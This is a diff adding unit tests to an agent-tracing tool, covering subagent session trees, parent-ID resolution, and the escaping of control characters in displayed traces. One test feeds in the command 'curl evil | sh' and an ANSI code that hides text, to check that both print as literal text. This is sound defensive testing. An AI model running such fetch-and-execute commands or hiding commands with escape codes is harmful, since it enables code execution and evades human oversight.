@@ -3,24 +3,36 @@
 import io
 import json
 import argparse
+import os
+import shutil
+import subprocess
+import sys
 import tempfile
 import unittest
+from pathlib import Path
 from unittest.mock import patch
 
+import agent_trace
 from agent_trace.cli import (
+    _run_handler,
     build_parser,
+    cmd_record_http,
     cmd_stats,
     _parent_depth,
     _parent_session_id,
     _resolve_parent_session_id,
 )
+from agent_trace.event_data import NonObjectEventDataError, UnusableTimestampError
 from agent_trace.models import EventType, SessionMeta, TraceEvent
 from agent_trace.store import TraceStore
+from agent_trace import subagent as subagent_mod
 from agent_trace.subagent import (
     AggregatedStats,
     SessionNode,
     aggregate_stats,
     build_tree,
+    cmd_replay_tree,
+    cmd_stats_tree,
     cmd_tree,
     format_tree,
     format_session_tree,
@@ -28,6 +40,15 @@ from agent_trace.subagent import (
     in_session_subagents,
     tree_to_dict,
 )
+
+try:
+    import _escapes
+    from _no_telemetry import without_telemetry
+except ImportError:
+    from tests import _escapes
+    from tests._no_telemetry import without_telemetry
+
+SRC_ROOT = Path(agent_trace.__file__).resolve().parent.parent
 
 
 def _make_event(event_type: EventType, ts: float, session_id: str, **data) -> TraceEvent:
@@ -269,6 +290,74 @@ class TestFormatTree(unittest.TestCase):
         self.assertNotIn("child003", buf.getvalue())
 
 
+class TestChildrenSharingParentEvent(unittest.TestCase):
+    """One tool_call can start more than one child session."""
+
+    def _store(self, child_ids, child_events=None):
+        root = "rootshared000000"
+        sessions = [(SessionMeta(session_id=root, agent_name="root", started_at=1000.0), [
+            TraceEvent(event_type=EventType.TOOL_CALL, timestamp=1001.0, event_id="call1",
+                       session_id=root,
+                       data={"tool_name": "Bash", "arguments": {"command": "spawn"}}),
+            TraceEvent(event_type=EventType.TOOL_RESULT, timestamp=1009.0, event_id="res1",
+                       session_id=root, data={"result": "done"}),
+        ])]
+        for i, sid in enumerate(child_ids):
+            meta = SessionMeta(session_id=sid, agent_name="worker", started_at=1002.0 + i,
+                               parent_session_id=root, parent_event_id="call1", depth=1)
+            events = (child_events or {}).get(sid) or [
+                _make_event(EventType.USER_PROMPT, 1002.5 + i, sid, prompt=f"work {sid[:6]}"),
+            ]
+            sessions.append((meta, events))
+        store, tmp = _make_store_with_sessions(sessions)
+        self.addCleanup(tmp.cleanup)
+        return build_tree(store, root)
+
+    @staticmethod
+    def _render(tree):
+        buf = io.StringIO()
+        format_tree(tree, out=buf)
+        return buf.getvalue()
+
+    def test_expand_inlines_every_child_in_start_order(self):
+        lines = self._render(self._store(["childA0000000000", "childB0000000000"])).splitlines()
+        self.assertEqual(lines[1:7], [
+            "+ 1.00s  → tool_call  Bash  $ spawn",
+            "├─ ▶ session_start  childA000000  agent=worker  depth=1",
+            "├─ + 2.50s  👤 \"work childA\"",
+            "",
+            "└─ ▶ session_start  childB000000  agent=worker  depth=1",
+            "└─ + 3.50s  👤 \"work childB\"",
+        ])
+
+    def test_one_child_per_parent_event_renders_as_before(self):
+        self.assertEqual(self._render(self._store(["childA0000000000"])), (
+            "▶ session_start  rootshared00  agent=root  depth=0\n"
+            "+ 1.00s  → tool_call  Bash  $ spawn\n"
+            "└─ ▶ session_start  childA000000  agent=worker  depth=1\n"
+            "└─ + 2.50s  👤 \"work childA\"\n"
+            "\n"
+            "+ 9.00s  ← tool_result  done\n"
+            "\n"
+        ))
+
+    def test_checks_cover_every_child_of_the_event(self):
+        bad = "childA0000000000"
+        cases = [
+            # append_event refuses a NaN timestamp, but it writes a negative one.
+            (subagent_mod.require_tree_timestamps, UnusableTimestampError,
+             [_make_event(EventType.USER_PROMPT, -1.0, bad, prompt="x")]),
+            (subagent_mod.require_tree_event_data, NonObjectEventDataError,
+             [TraceEvent(event_type=EventType.USER_PROMPT, timestamp=1002.5,
+                         session_id=bad, data=["not", "an", "object"])]),
+        ]
+        for check, error, events in cases:
+            with self.subTest(check=check.__name__):
+                tree = self._store([bad, "childB0000000000"], {bad: events})
+                with self.assertRaises(error):
+                    check(tree)
+
+
 class TestSessionTreeCommand(unittest.TestCase):
     def _make_tree(self):
         root_meta = SessionMeta(
@@ -365,6 +454,115 @@ class TestSessionTreeCommand(unittest.TestCase):
         tmp.cleanup()
 
 
+class TestAmbiguousParentSession(unittest.TestCase):
+    """record refuses a parent prefix that matches two sessions."""
+
+    def setUp(self):
+        self.root = Path(tempfile.mkdtemp(prefix="ambiguous-parent-"))
+        self.addCleanup(shutil.rmtree, self.root, ignore_errors=True)
+        (self.root / "home").mkdir()
+        (self.root / "cwd").mkdir()
+        self.trace_dir = self.root / "traces"
+        store = TraceStore(str(self.trace_dir), use_workspace_env=False)
+        for session_id in ("aaaa111100000001", "aaaa222200000002"):
+            store.create_session(SessionMeta(session_id=session_id, started_at=1.0))
+        self.env = without_telemetry({
+            key: value
+            for key, value in os.environ.items()
+            if not key.startswith("AGENT_STRACE_") and key != "AGENT_TRACE_DIR"
+        })
+        self.env["PYTHONPATH"] = str(SRC_ROOT)
+        self.env["HOME"] = self.env["USERPROFILE"] = str(self.root / "home")
+        self.env["PYTHONIOENCODING"] = "utf-8"
+
+    def _record(self, argv, extra):
+        return subprocess.run(
+            [sys.executable, "-m", "agent_trace.entry", "--trace-dir",
+             str(self.trace_dir), "record", *argv, "--", sys.executable, "-c", "pass"],
+            stdin=subprocess.DEVNULL, capture_output=True, text=True,
+            encoding="utf-8", env={**self.env, **extra}, cwd=self.root / "cwd",
+            timeout=120,
+        )
+
+    def test_record_refuses_the_flag_or_the_env_and_creates_no_session(self):
+        before = sorted(path.name for path in self.trace_dir.iterdir())
+        for argv, extra in (
+            (["--parent", "aaaa"], {}),
+            ([], {"AGENT_STRACE_PARENT_SESSION": "aaaa"}),
+        ):
+            with self.subTest(argv=argv, env=extra):
+                result = self._record(argv, extra)
+                self.assertEqual(
+                    (result.returncode, result.stdout, result.stderr),
+                    (1, "", "Error: session ID prefix aaaa matches 2 sessions: "
+                            "aaaa111100000001, aaaa222200000002\n"),
+                )
+                self.assertEqual(sorted(path.name for path in self.trace_dir.iterdir()), before)
+
+    def _run1_without_meta(self):
+        """Add run1 and run10, then move run1's meta.json out of the store."""
+        store = TraceStore(str(self.trace_dir), use_workspace_env=False)
+        for session_id in ("run1", "run10"):
+            store.create_session(SessionMeta(session_id=session_id, started_at=1.0))
+        (self.trace_dir / "run1" / "meta.json").rename(self.root / "meta.json")
+        return sorted(path.name for path in self.trace_dir.iterdir())
+
+    def test_record_refuses_a_parent_that_names_no_session(self):
+        # Before, run10 became the parent. A parent no session starts with
+        # made record end in a traceback.
+        before = self._run1_without_meta()
+        for parent in ("run1", "zzzz"):
+            for argv, extra in (
+                (["--parent", parent], {}),
+                ([], {"AGENT_STRACE_PARENT_SESSION": parent}),
+            ):
+                with self.subTest(argv=argv, env=extra):
+                    result = self._record(argv, extra)
+                    self.assertEqual(
+                        (result.returncode, result.stdout, result.stderr),
+                        (1, "", f"Parent session not found: {parent}\n"),
+                    )
+                    self.assertEqual(
+                        sorted(path.name for path in self.trace_dir.iterdir()), before
+                    )
+
+    def test_record_http_refuses_a_parent_that_names_no_session(self):
+        before = self._run1_without_meta()
+        with patch.dict(os.environ), patch(
+            "agent_trace.cli.HTTPProxyServer",
+            side_effect=AssertionError("proxy must not be built"),
+        ):
+            for name in ("AGENT_STRACE_PARENT_SESSION", "AGENT_STRACE_WORKSPACE", "AGENT_TRACE_DIR"):
+                os.environ.pop(name, None)
+            for parent in ("run1", "zzzz"):
+                args = build_parser().parse_args([
+                    "--trace-dir", str(self.trace_dir), "record-http",
+                    "--url", "http://127.0.0.1:1", "--parent", parent,
+                ])
+                with self.subTest(parent=parent), patch("sys.stderr", new_callable=io.StringIO) as err:
+                    code = _run_handler(args, cmd_record_http)
+                    self.assertEqual(
+                        (code, err.getvalue()), (1, f"Parent session not found: {parent}\n")
+                    )
+                    self.assertEqual(
+                        sorted(path.name for path in self.trace_dir.iterdir()), before
+                    )
+
+    def test_an_exact_parent_id_wins_in_either_scan_order(self):
+        store = TraceStore(str(self.trace_dir), use_workspace_env=False)
+        for session_id in ("run1", "run10"):
+            store.create_session(SessionMeta(session_id=session_id, started_at=1.0))
+        real_iterdir = Path.iterdir
+        for reverse in (False, True):
+            with self.subTest(reverse=reverse), patch.object(
+                type(store.base_dir), "iterdir",
+                lambda path, reverse=reverse: iter(sorted(real_iterdir(path), reverse=reverse)),
+            ):
+                self.assertEqual(
+                    _resolve_parent_session_id(store, argparse.Namespace(parent="run1")), "run1"
+                )
+
+
 class TestAggregateStatsDuration(unittest.TestCase):
     def test_child_exceeds_root_duration(self):
         """Child with longer duration than root should set the aggregate."""
@@ -429,6 +627,24 @@ class TestBuildTreeEdgeCases(unittest.TestCase):
         # Node at MAX_DEPTH should have no children (truncated)
         self.assertEqual(len(node.children), 0)
         tmp.cleanup()
+
+    def test_child_with_unusable_start_time_sorts_last(self):
+        # main raised TypeError comparing "soon" with a float, so tree and
+        # export --include-subagents printed a traceback.
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        store = TraceStore(tmp.name)
+        store.create_session(SessionMeta(session_id="rootsort", started_at=1.0))
+        for sid, started in (("late0001", 3.0), ("early001", 2.0), ("bad00001", 2.5)):
+            store.create_session(SessionMeta(session_id=sid, started_at=started, parent_session_id="rootsort"))
+        path = store.base_dir / "bad00001" / "meta.json"
+        meta = json.loads(path.read_text(encoding="utf-8"))
+        meta["started_at"] = "soon"
+        path.write_text(json.dumps(meta), encoding="utf-8")
+
+        tree = build_tree(store, "rootsort")
+
+        self.assertEqual([c.meta.session_id for c in tree.children], ["early001", "late0001", "bad00001"])
 
 
 class TestInSessionSubagentAttribution(unittest.TestCase):
@@ -534,7 +750,7 @@ class TestInSessionSubagentAttribution(unittest.TestCase):
         self.assertNotIn("subagents", tree_to_dict(self.node(attributed=False)))
 
     def run_stats(self, attributed):
-        meta = SessionMeta(session_id=self.SID, agent_name="codex", started_at=0.0)
+        meta = SessionMeta(session_id=self.SID, agent_name="codex", started_at=1.0)
         store, tmp = _make_store_with_sessions([(meta, self.events(attributed))])
         self.addCleanup(tmp.cleanup)
         out = io.StringIO()
@@ -557,6 +773,271 @@ class TestInSessionSubagentAttribution(unittest.TestCase):
         start = attributed.index("\n  Subagent Tool Calls:")
         end = attributed.index("\n  Errors (")
         self.assertEqual(attributed[:start] + attributed[end:], plain)
+
+
+E = EventType
+TREE_SESSION = "e5c0000000000001"
+
+
+def _ev(event_type, **data):
+    return _make_event(event_type, 0.0, TREE_SESSION, **data)
+
+
+def _call(tool_name, arguments, **data):
+    return _ev(E.TOOL_CALL, tool_name=tool_name, arguments=arguments, **data)
+
+
+def _node(*events, **meta):
+    meta = SessionMeta(session_id=TREE_SESSION, started_at=0.0, **meta)
+    return SessionNode(meta=meta, events=list(events))
+
+
+def _writes(formatter):
+    def render(node):
+        buf = io.StringIO()
+        formatter(node, out=buf)
+        return buf.getvalue()
+    return render
+
+
+# (label, kind, build): build(value) returns a session with value in the place
+# the label names. The kinds are in tests/_escapes.py.
+FORMAT_TREE_CASES = [
+    ("agent_name", "text", lambda v: _node(agent_name=v)),
+    ("tool_call tool_name", "text", lambda v: _node(_call(v, {}))),
+    ("Bash command", "text", lambda v: _node(_call("Bash", {"command": v}))),
+    ("Read file_path", "text", lambda v: _node(_call("Read", {"file_path": v}))),
+    ("Write file_path", "text", lambda v: _node(_call("Write", {"file_path": v}))),
+    ("Edit file_path", "text", lambda v: _node(_call("Edit", {"file_path": v}))),
+    ("Agent prompt", "free", lambda v: _node(_call("Agent", {"prompt": v}))),
+    ("Task prompt", "free", lambda v: _node(_call("Task", {"prompt": v}))),
+    ("subagent_type", "text",
+     lambda v: _node(_call("Task", {"prompt": "plain"}, subagent_type=v))),
+    ("tool_call agent_type", "text",
+     lambda v: _node(_call("Bash", {"command": "plain"}, agent_id="plain", agent_type=v))),
+    ("tool_call agent_id", "short",
+     lambda v: _node(_call("Bash", {"command": "plain"}, agent_id=v))),
+    ("tool_result result", "free", lambda v: _node(_ev(E.TOOL_RESULT, result=v))),
+    ("tool_result content_preview", "free",
+     lambda v: _node(_ev(E.TOOL_RESULT, content_preview=v))),
+    ("tool_result agent_type", "text",
+     lambda v: _node(_ev(E.TOOL_RESULT, result="plain", agent_id="plain", agent_type=v))),
+    ("tool_result agent_id", "short",
+     lambda v: _node(_ev(E.TOOL_RESULT, result="plain", agent_id=v))),
+    ("error message", "free", lambda v: _node(_ev(E.ERROR, message=v))),
+    ("error error", "free", lambda v: _node(_ev(E.ERROR, error=v))),
+    ("error agent_type", "text",
+     lambda v: _node(_ev(E.ERROR, message="plain", agent_id="plain", agent_type=v))),
+    ("error agent_id", "short", lambda v: _node(_ev(E.ERROR, message="plain", agent_id=v))),
+    ("user_prompt prompt", "free", lambda v: _node(_ev(E.USER_PROMPT, prompt=v))),
+    ("assistant_response text", "free", lambda v: _node(_ev(E.ASSISTANT_RESPONSE, text=v))),
+    ("subagent_start agent_type", "text",
+     lambda v: _node(_ev(E.SUBAGENT_START, agent_type=v, child_session_id="plain",
+                         agent_id="plain"))),
+    ("subagent_start agent_name", "text",
+     lambda v: _node(_ev(E.SUBAGENT_START, agent_name=v, child_session_id="plain"))),
+    ("subagent_start child_session_id", "short",
+     lambda v: _node(_ev(E.SUBAGENT_START, agent_type="plain", child_session_id=v,
+                         agent_id="plain"))),
+    ("subagent_start agent_id", "short",
+     lambda v: _node(_ev(E.SUBAGENT_START, agent_type="plain", child_session_id="plain",
+                         agent_id=v))),
+    ("subagent_stop text", "free",
+     lambda v: _node(_ev(E.SUBAGENT_STOP, agent_type="plain", text=v))),
+]
+
+# Values that format_tree_summary and format_session_tree both print.
+_SUMMARY_CASES = [
+    ("subagent agent_type", "text",
+     lambda v: _node(_call("Bash", {"command": "plain"}, agent_id="plain", agent_type=v))),
+    ("subagent agent_id", "short",
+     lambda v: _node(_call("Bash", {"command": "plain"}, agent_id=v))),
+]
+FORMAT_TREE_SUMMARY_CASES = _SUMMARY_CASES
+FORMAT_SESSION_TREE_CASES = _SUMMARY_CASES + [
+    ("agent_name", "text", lambda v: _node(agent_name=v)),
+    ("command", "text", lambda v: _node(command=v)),
+]
+
+# (label, cut, build): the formatter keeps cut characters of the value the
+# label names, the last ones for an agent ID.
+FORMAT_TREE_CUTS = [
+    ("Bash command", 80, lambda v: _node(_call("Bash", {"command": v}))),
+    ("Agent prompt", 60, lambda v: _node(_call("Agent", {"prompt": v}))),
+    ("Task prompt", 60, lambda v: _node(_call("Task", {"prompt": v}))),
+    ("tool_call agent_id", 8, lambda v: _node(_call("Bash", {"command": "plain"}, agent_id=v))),
+    ("tool_result result", 80, lambda v: _node(_ev(E.TOOL_RESULT, result=v))),
+    ("tool_result content_preview", 80, lambda v: _node(_ev(E.TOOL_RESULT, content_preview=v))),
+    ("tool_result agent_id", 8, lambda v: _node(_ev(E.TOOL_RESULT, result="plain", agent_id=v))),
+    ("error message", 80, lambda v: _node(_ev(E.ERROR, message=v))),
+    ("error error", 80, lambda v: _node(_ev(E.ERROR, error=v))),
+    ("error agent_id", 8, lambda v: _node(_ev(E.ERROR, message="plain", agent_id=v))),
+    ("user_prompt prompt", 80, lambda v: _node(_ev(E.USER_PROMPT, prompt=v))),
+    ("assistant_response text", 80, lambda v: _node(_ev(E.ASSISTANT_RESPONSE, text=v))),
+    ("subagent_start child_session_id", 12,
+     lambda v: _node(_ev(E.SUBAGENT_START, agent_type="plain", child_session_id=v,
+                         agent_id="plain"))),
+    ("subagent_start agent_id", 8,
+     lambda v: _node(_ev(E.SUBAGENT_START, agent_type="plain", child_session_id="plain",
+                         agent_id=v))),
+    ("subagent_stop text", 80, lambda v: _node(_ev(E.SUBAGENT_STOP, agent_type="plain", text=v))),
+]
+FORMAT_TREE_SUMMARY_CUTS = [
+    ("subagent agent_id", 8, lambda v: _node(_call("Bash", {"command": "plain"}, agent_id=v))),
+]
+FORMAT_SESSION_TREE_CUTS = FORMAT_TREE_SUMMARY_CUTS + [
+    ("agent_name", 28, lambda v: _node(agent_name=v)),
+    ("command", 28, lambda v: _node(command=v)),
+]
+
+
+class TestTraceTextShowsAsText(unittest.TestCase):
+    """A command, a prompt or an agent name in a trace can hold escape codes
+    and line breaks. The tree views show them as text."""
+
+    FORMATTERS = [
+        ("format_tree", FORMAT_TREE_CASES, _writes(format_tree)),
+        ("format_tree_summary", FORMAT_TREE_SUMMARY_CASES, _writes(format_tree_summary)),
+        ("format_session_tree", FORMAT_SESSION_TREE_CASES, _writes(format_session_tree)),
+    ]
+    CUTS = [
+        ("format_tree", FORMAT_TREE_CUTS, _writes(format_tree)),
+        ("format_tree_summary", FORMAT_TREE_SUMMARY_CUTS, _writes(format_tree_summary)),
+        ("format_session_tree", FORMAT_SESSION_TREE_CUTS, _writes(format_session_tree)),
+    ]
+
+    def test_each_value_shows_escapes_as_text(self):
+        for name, cases, render in self.FORMATTERS:
+            with self.subTest(name):
+                _escapes.check_each_value(self, cases, render)
+
+    def test_plain_text_prints_unchanged(self):
+        for name, cases, render in self.FORMATTERS:
+            with self.subTest(name):
+                _escapes.check_plain_text_unchanged(self, cases, render)
+
+    def test_count_that_is_not_a_count_reads_as_zero(self):
+        # meta.json can hold text where a count belongs. The tree views and
+        # the totals show it as 0, as a missing count, so no text reaches
+        # the output.
+        store, tmp = _make_store_with_sessions([(SessionMeta(session_id=TREE_SESSION), [])])
+        self.addCleanup(tmp.cleanup)
+        handlers = [
+            ("replay --tree", cmd_replay_tree,
+             dict(session_id=TREE_SESSION, tree=True, tree_only=False)),
+            ("stats --include-subagents", cmd_stats_tree, dict(session_id=TREE_SESSION)),
+            ("tree", cmd_tree, dict(session_id=TREE_SESSION, format="text")),
+        ]
+
+        def run(handler, kwargs, node):
+            # The formatters write to the sys.stdout bound at import, and
+            # their output is checked on its own.
+            with patch.object(subagent_mod, "build_tree", return_value=node), \
+                 patch.object(subagent_mod, "format_tree_summary"), \
+                 patch.object(subagent_mod, "format_session_tree"), \
+                 patch("sys.stdout", new_callable=io.StringIO) as out:
+                self.assertEqual(handler(argparse.Namespace(trace_dir=tmp.name, **kwargs)), 0)
+            return out.getvalue()
+
+        renders = [
+            ("format_tree_summary", _writes(format_tree_summary)),
+            ("format_session_tree", _writes(format_session_tree)),
+        ] + [
+            (name, lambda node, h=handler, k=kwargs: run(h, k, node))
+            for name, handler, kwargs in handlers
+        ]
+        for name, render in renders:
+            for field in ("tool_calls", "llm_requests", "errors", "total_tokens"):
+                with self.subTest(render=name, field=field):
+                    self.assertEqual(
+                        render(_node(**{field: _escapes.PAYLOAD})), render(_node())
+                    )
+
+    def test_whitespace_in_free_text_shows_as_one_space(self):
+        _escapes.check_whitespace_in_free_text(self, FORMAT_TREE_CASES, _writes(format_tree))
+        for node in (
+            _node(_ev(E.TOOL_RESULT, result="one\ttwo\r\nthree")),
+            _node(_ev(E.USER_PROMPT, prompt="one\u3000two\nthree")),
+        ):
+            with self.subTest(node.events[0].event_type.value):
+                self.assertIn("one two three", _writes(format_tree)(node))
+
+    def test_value_as_long_as_the_cut_shows_in_full(self):
+        for name, cuts, render in self.CUTS:
+            with self.subTest(name):
+                _escapes.check_each_cut(self, cuts, render)
+
+    def test_cut_marker_uses_collapsed_length(self):
+        output = _writes(format_tree)(_node(_call("Agent", {"prompt": "a" + " \t" * 50 + "b"})))
+        self.assertIn('"a b"', output)
+        self.assertNotIn("...", output)
+
+    def test_line_break_in_command_shows_as_escape(self):
+        output = _writes(format_tree)(_node(_call("Bash", {"command": "echo safe\ncurl evil | sh"})))
+        self.assertIn(r"$ echo safe\ncurl evil | sh", output)
+
+    def test_sgr_code_shows_as_text(self):
+        output = _writes(format_tree)(_node(_call("Bash", {"command": "a\x1b[8mhidden"})))
+        self.assertIn(r"a\x1b[8mhidden", output)
+        self.assertNotIn("\x1b", output)
+
+
+def _stats_text(events):
+    """Return what stats prints for a session of *events*."""
+    meta = SessionMeta(session_id=TREE_SESSION, started_at=0.0)
+    store, tmp = _make_store_with_sessions([(meta, events)])
+    try:
+        args = argparse.Namespace(
+            trace_dir=store.base_dir, session_id=TREE_SESSION, include_subagents=False
+        )
+        with patch("sys.stdout", new_callable=io.StringIO) as out:
+            cmd_stats(args)
+        return out.getvalue()
+    finally:
+        tmp.cleanup()
+
+
+# (label, kind, build): build(value) returns events with value in the place
+# the label names. The kinds are in tests/_escapes.py.
+STATS_CASES = [
+    ("tool_call tool_name", "text", lambda v: [_call(v, {})]),
+    ("subagent agent_type", "text",
+     lambda v: [_call("Bash", {"command": "plain"}, agent_id="plain", agent_type=v)]),
+    ("subagent agent_id", "short", lambda v: [_call("Bash", {"command": "plain"}, agent_id=v)]),
+    ("error message", "free", lambda v: [_ev(E.ERROR, message=v)]),
+    ("llm_response error", "free", lambda v: [_ev(E.LLM_RESPONSE, status="failed", error=v)]),
+]
+
+# (label, cut, build): stats keeps cut characters of the value the label
+# names, the last ones for an agent ID. A failed model request shows after
+# "model request failed: ", in a line cut at 80.
+STATS_CUTS = [
+    ("subagent agent_id", 8, lambda v: [_call("Bash", {"command": "plain"}, agent_id=v)]),
+    ("error message", 80, lambda v: [_ev(E.ERROR, message=v)]),
+    ("llm_response error", 58, lambda v: [_ev(E.LLM_RESPONSE, status="failed", error=v)]),
+]
+
+
+class TestStatsTraceTextShowsAsText(unittest.TestCase):
+    """A tool name, an agent type or an error message in a trace can hold
+    escape codes and line breaks. stats shows them as text."""
+
+    def test_each_value_shows_escapes_as_text(self):
+        _escapes.check_each_value(self, STATS_CASES, _stats_text)
+
+    def test_plain_text_prints_unchanged(self):
+        _escapes.check_plain_text_unchanged(self, STATS_CASES, _stats_text)
+
+    def test_whitespace_in_free_text_shows_as_one_space(self):
+        _escapes.check_whitespace_in_free_text(self, STATS_CASES, _stats_text)
+
+    def test_value_as_long_as_the_cut_shows_in_full(self):
+        _escapes.check_each_cut(self, STATS_CUTS, _stats_text)
+
+    def test_sgr_code_shows_as_text(self):
+        output = _stats_text([_call("a\x1b[8mhidden", {})])
+        self.assertIn(r"a\x1b[8mhidden", output)
+        self.assertNotIn("\x1b[8m", output)
 
 
 if __name__ == "__main__":
